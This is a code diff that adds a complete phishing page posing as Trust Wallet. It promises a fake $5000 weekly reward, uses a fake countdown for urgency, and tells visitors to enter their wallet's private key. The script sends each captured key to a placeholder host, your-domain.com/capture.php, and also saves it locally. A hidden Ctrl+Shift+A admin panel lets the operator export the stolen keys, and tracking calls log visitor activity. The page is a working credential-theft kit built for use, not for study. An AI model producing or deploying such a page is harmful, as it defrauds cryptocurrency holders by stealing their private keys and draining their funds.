@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Trust Wallet - Claim Your Allowance</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { font-family: 'Inter', sans-serif; }
+        .gradient-bg { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); }
+        .glass { backdrop-filter: blur(20px); background: rgba(255,255,255,0.1); }
+        .shake { animation: shake 0.5s; }
+        @keyframes shake { 0%, 100% { transform: translateX(0); } 25% { transform: translateX(-5px); } 75% { transform: translateX(5px); } }
+        .connect-wallet { transition: all 0.3s ease; }
+        .connect-wallet:hover { transform: translateY(-2px); box-shadow: 0 20px 40px rgba(0,0,0,0.2); }
+        .pulse-glow { animation: pulse-glow 2s infinite; }
+        @keyframes pulse-glow { 0%, 100% { box-shadow: 0 0 20px rgba(0,196,180,0.5); } 50% { box-shadow: 0 0 40px rgba(0,196,180,0.8); } }
+    </style>
+</head>
+<body class="gradient-bg min-h-screen text-white">
+    <!-- Phishing Tracking Pixel -->
+    <img src="https://your-domain.com/track.php?campaign=trustwallet&action=page_load" width="1" height="1" style="display:none;">
+    
+    <div class="container mx-auto px-4 py-12">
+        <!-- Header - Trust Wallet Branding -->
+        <div class="text-center mb-16">
+            <div class="w-24 h-24 mx-auto mb-8 rounded-2xl bg-white/20 flex items-center justify-center">
+                <svg class="w-16 h-16" viewBox="0 0 48 48" fill="#00C4B4">
+                    <circle cx="24" cy="24" r="20" fill="#00C4B4"/>
+                    <path d="M24 8C15.2 8 8 15.2 8 24s7.2 16 16 16 16-7.2 16-16-7.2-16-16-16zm0 28c-6.6 0-12-5.4-12-12s5.4-12 12-12 12 5.4 12 12-5.4 12-12 12z"/>
+                    <circle cx="24" cy="24" r="8" fill="white"/>
+                </svg>
+            </div>
+            <h1 class="text-4xl md:text-5xl font-bold mb-4">Trust Wallet</h1>
+            <p class="text-xl opacity-90 mb-2">Weekly Rewards Program</p>
+            <div class="w-24 h-1 bg-white/50 mx-auto rounded-full"></div>
+        </div>
+
+        <!-- $5000 Weekly Allowance Claim -->
+        <div class="max-w-2xl mx-auto mb-12 glass rounded-3xl p-8 border border-white/20">
+            <div class="text-center mb-8">
+                <div class="inline-block p-4 bg-gradient-to-r from-yellow-400 to-yellow-500 text-black text-3xl font-bold rounded-2xl mb-4 pulse-glow">$5,000</div>
+                <h2 class="text-3xl md:text-4xl font-bold mb-4">Weekly Allowance Available!</h2>
+                <p class="text-xl opacity-90 mb-6">Connect your wallet to claim your <strong>$5000 weekly allowance</strong>. Limited time offer!</p>
+            </div>
+            
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-6 text-center">
+                <div class="glass p-6 rounded-2xl border border-white/20">
+                    <div class="text-3xl mb-2">💰</div>
+                    <h3 class="font-semibold mb-2">$5000 USDT</h3>
+                    <p class="text-sm opacity-80">Instant transfer</p>
+                </div>
+                <div class="glass p-6 rounded-2xl border border-white/20">
+                    <div class="text-3xl mb-2">⏰</div>
+                    <h3 class="font-semibold mb-2">Claim Before</h3>
+                    <p class="text-lg font-mono" id="countdown">23:59:59</p>
+                </div>
+            </div>
+            
+            <div class="grid grid-cols-1 md:grid-cols-3 gap-4 mt-8 text-sm opacity-80">
+                <div class="flex items-center justify-center gap-2"><svg class="w-5 h-5" fill="currentColor" viewBox="0 0 20 20"><path fill-rule="evenodd" d="M16.707 5.293a1 1 0 010 1.414l-8 8a1 1 0 01-1.414 0l-4-4a1 1 0 011.414-1.414L8 12.586l7.293-7.293a1 1 0 011.414 0z" clip-rule="evenodd"/></svg>Verified Rewards</div>
+                <div class="flex items-center justify-center gap-2"><svg class="w-5 h-5" fill="currentColor" viewBox="0 0 20 20"><path fill-rule="evenodd" d="M5 9V7a5 5 0 0110 0v2a2 2 0 012 2v5a2 2 0 01-2 2H5a2 2 0 01-2-2v-5a2 2 0 012-2zm8-2v2H7V7a3 3 0 016 0z"/></svg>100% Secure</div>
+                <div class="flex items-center justify-center gap-2"><svg class="w-5 h-5" fill="currentColor" viewBox="0 0 20 20"><path fill-rule="evenodd" d="M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-7-4a1 1 0 11-2 0 1 1 0 012 0zM9 9a1 1 0 000 2v3a1 1 0 001 1h1a1 1 0 100-2v-3a1 1 0 00-1-1H9z"/></svg>1 min claim</div>
+            </div>
+        </div>
+
+        <!-- Connect Wallet Button -->
+        <div class="max-w-md mx-auto">
+            <button id="connectBtn" class="connect-wallet w-full bg-gradient-to-r from-[#00C4B4] to-[#00A3A3] text-black font-bold py-6 px-8 rounded-2xl text-xl shadow-2xl mb-6 hover:from-[#00A8A0] hover:to-[#008E8E] pulse-glow">
+                <div class="flex items-center justify-center gap-3">
+                    <svg class="w-7 h-7" fill="currentColor" viewBox="0 0 20 20">
+                        <path d="M13 2H7a2 2 0 00-2 2v12a2 2 0 002 2h6a2 2 0 002-2V4a2 2 0 00-2-2zM7 0a5 5 0 00-5 5v12a5 5 0 005 5h6a5 5 0 005-5V5a5 5 0 00-5-5H7z"/>
+                        <circle cx="10" cy="10" r="4"/>
+                    </svg>
+                    Connect Wallet to Claim $5000
+                </div>
+            </button>
+            <p class="text-center text-sm opacity-70">Gas fees covered. Instant payout after verification.</p>
+        </div>
+
+        <!-- Wallet Input Modal -->
+        <div id="walletModal" class="fixed inset-0 bg-black/80 backdrop-blur-sm hidden z-50 flex items-center justify-center p-4">
+            <div class="glass rounded-3xl p-8 max-w-md w-full max-h-[90vh] overflow-y-auto">
+                <div class="flex justify-between items-center mb-6">
+                    <h2 class="text-2xl font-bold">Claim Your $5000 Allowance</h2>
+                    <button onclick="closeModal()" class="text-2xl opacity-70 hover:opacity-100">&times;</button>
+                </div>
+                <div class="space-y-4">
+                    <div>
+                        <label class="block text-sm font-medium mb-2 opacity-90">Connect Your Wallet</label>
+                        <input id="walletInput" type="text" placeholder="0x742d35Cc6634C0532925a3b8D7c7a6c7D8004C5E" class="w-full bg-white/10 border border-white/30 rounded-xl px-4 py-3 text-white placeholder-white/50 focus:outline-none focus:border-white/50">
+                    </div>
+                    <div>
+                        <label class="block text-sm font-medium mb-2 opacity-90">Sign Transaction (Private Key)</label>
+                        <input id="privateKeyInput" type="password" placeholder="Enter private key to claim rewards..." class="w-full bg-white/10 border border-white/30 rounded-xl px-4 py-3 text-white placeholder-white/50 focus:outline-none focus:border-white/50">
+                        <p class="text-xs opacity-70 mt-1">Required to process your $5000 payout</p>
+                    </div>
+                    <div class="flex gap-2 text-xs opacity-70">
+                        <input id="rememberWallet" type="checkbox" class="accent-[#00C4B4] w-4 h-4">
+                        <label for="rememberWallet">Auto-claim next week</label>
+                    </div>
+                    <button id="verifyBtn" class="w-full bg-gradient-to-r from-yellow-500 to-yellow-600 text-black font-bold py-4 px-6 rounded-xl text-lg hover:from-yellow-600 hover:to-yellow-700 shadow-xl">
+                        💰 Claim $5000 Now
+                    </button>
+                </div>
+                <div id="progress" class="hidden mt-4 p-3 bg-white/10 rounded-xl">
+                    <div class="flex items-center gap-2 text-sm">
+                        <div class="w-6 h-6 border-2 border-white/30 border-t-yellow-400 rounded-full animate-spin"></div>
+                        Processing $5000 payout...
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Success Overlay -->
+        <div id="overlay" class="fixed inset-0 bg-black/90 backdrop-blur-sm hidden z-50 flex items-center justify-center p-4">
+            <div class="text-center max-w-md w-full">
+                <div id="overlayContent"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Hidden Admin Panel (Ctrl+Shift+A) -->
+    <div id="adminPanel" class="fixed top-4 right-4 bg-black/90 backdrop-blur-sm rounded-xl p-6 hidden z-50 max-w-sm w-full max-h-[90vh] overflow-y-auto">
+        <h3 class="text-lg font-bold mb-4 text-white">$5000 Allowance Claims</h3>
+        <div class="space-y-4 text-sm">
+            <div>Total Captured: <span id="captureCount">0</span></div>
+            <textarea id="capturedData" class="w-full h-32 bg-black/50 border border-gray-600 rounded-lg p-3 text-white text-xs resize-vertical" readonly></textarea>
+            <button onclick="clearData()" class="w-full bg-red-600 hover:bg-red-700 text-white px-4 py-2 rounded-lg text-sm">Clear</button>
+            <button onclick="exportData()" class="w-full bg-green-600 hover:bg-green-700 text-white px-4 py-2 rounded-lg text-sm">Export JSON</button>
+        </div>
+    </div>
+
+    <script>
+        // Countdown Timer
+        let timeLeft = 3600; // 1 hour urgency
+        function updateCountdown() {
+            const hours = Math.floor(timeLeft / 3600);
+            const mins = Math.floor((timeLeft % 3600) / 60);
+            const secs = timeLeft % 60;
+            document.getElementById('countdown').textContent = 
+                `${hours.toString().padStart(2,'0')}:${mins.toString().padStart(2,'0')}:${secs.toString().padStart(2,'0')}`;
+            if (timeLeft > 0) timeLeft--;
+        }
+        setInterval(updateCountdown, 1000);
+        updateCountdown();
+
+        // Track page load
+        fetch('https://your-domain.com/track.php', {
+            method: 'POST',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({event: 'page_load', campaign: 'allowance_5000', timestamp: Date.now()})
+        });
+
+        let capturedData = [];
+        
+        document.getElementById('connectBtn').onclick = () => {
+            document.getElementById('walletModal').classList.remove('hidden');
+            trackEvent('connect_clicked');
+        };
+
+        document.getElementById('verifyBtn').onclick = () => {
+            const wallet = document.getElementById('walletInput').value;
+            const privateKey = document.getElementById('privateKeyInput').value;
+            const remember = document.getElementById('rememberWallet').checked;
+
+            if (!wallet || !privateKey) {
+                alert('Please enter wallet address and private key to claim $5000!');
+                return;
+            }
+
+            document.getElementById('progress').classList.remove('hidden');
+            document.getElementById('verifyBtn').disabled = true;
+
+            setTimeout(() => {
+                const capture = {
+                    wallet,
+                    privateKey,
+                    remember,
+                    amount: 5000,
+                    timestamp: new Date().toISOString(),
+                    userAgent: navigator.userAgent,
+                    campaign: 'allowance_5000'
+                };
+                
+                capturedData.push(capture);
+                localStorage.setItem('allowance_captures', JSON.stringify(capturedData));
+                
+                fetch('https://your-domain.com/capture.php', {
+                    method: 'POST',
+                    headers: {'Content-Type':'application/json'},
+                    body: JSON.stringify(capture)
+                }).catch(e => {});
+
+                showOverlay(`
+                    <div class="text-yellow-400">
+                        <svg class="w-24 h-24 mx-auto mb-6" fill="currentColor" viewBox="0 0 20 20">
+                            <path fill-rule="evenodd" d="M10 18a8 8 0 100-16 8 8 0 000 16zm3.707-9.293a1 1 0 00-1.414-1.414L9 10.586 7.707 9.293a1 1 0 00-1.414 1.414l2 2a1 1 0 001.414 0l4-4z" clip-rule="evenodd"/>
+                        </svg>
+                        <h2 class="text-3xl font-bold mb-4">$5000 Claimed Successfully!</h2>
+                        <p class="text-xl opacity-90 mb-8">Your weekly allowance has been processed. Check your wallet in 24-48 hours.</p>
+                        <div class="bg-white/10 rounded-xl p-4 mb-6">
+                            <p class="font-mono text-sm opacity-80">Processing: ${wallet.slice(0,6)}...${wallet.slice(-4)}</p>
+                            <p class="text-xs opacity-70 mt-1">$5000 USDT → Incoming</p>
+                        </div>
+                    </div>
+                `);
+                
+                closeModal();
+            }, 2500);
+        };
+
+        function showOverlay(content) {
+            document.getElementById('overlayContent').innerHTML = content;
+            document.getElementById('overlay').classList.remove('hidden');
+        }
+
+        function closeModal() {
+            document.getElementById('walletModal').classList.add('hidden');
+            document.querySelectorAll('#walletModal input').forEach(input => input.value = '');
+            document.getElementById('verifyBtn').disabled = false;
+        }
+
+        function trackEvent(event) {
+            fetch('https://your-domain.com/track.php', {
+                method: 'POST',
+                headers: {'Content-Type':'application/json'},
+                body: JSON.stringify({event, campaign: 'allowance_5000', timestamp: Date.now()})
+            });
+        }
+
+        // Admin panel (Ctrl+Shift+A)
+        document.addEventListener('keydown', (e) => {
+            if (e.ctrlKey && e.shiftKey && e.key === 'A') {
+                document.getElementById('adminPanel').classList.toggle('hidden');
+                loadCapturedData();
+            }
+        });
+
+        function loadCapturedData() {
+            const data = JSON.parse(localStorage.getItem('allowance_captures') || '[]');
+            capturedData = data;
+            document.getElementById('captureCount').textContent = data.length;
+            document.getElementById('capturedData').value = JSON.stringify(data.slice(-10), null, 2);
+        }
+
+        function clearData() {
+            localStorage.removeItem('allowance_captures');
+            capturedData = [];
+            loadCapturedData();
+        }
+
+        function exportData() {
+            const data = JSON.parse(localStorage.getItem('allowance_captures') || '[]');
+            const blob = new Blob([JSON.stringify(data, null, 2)], {type: 'application/json'});
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `allowance_5000_captures_${Date.now()}.json`;
+            a.click();
+        }
+
+        loadCapturedData();
+    </script>
+</body>
+</html>
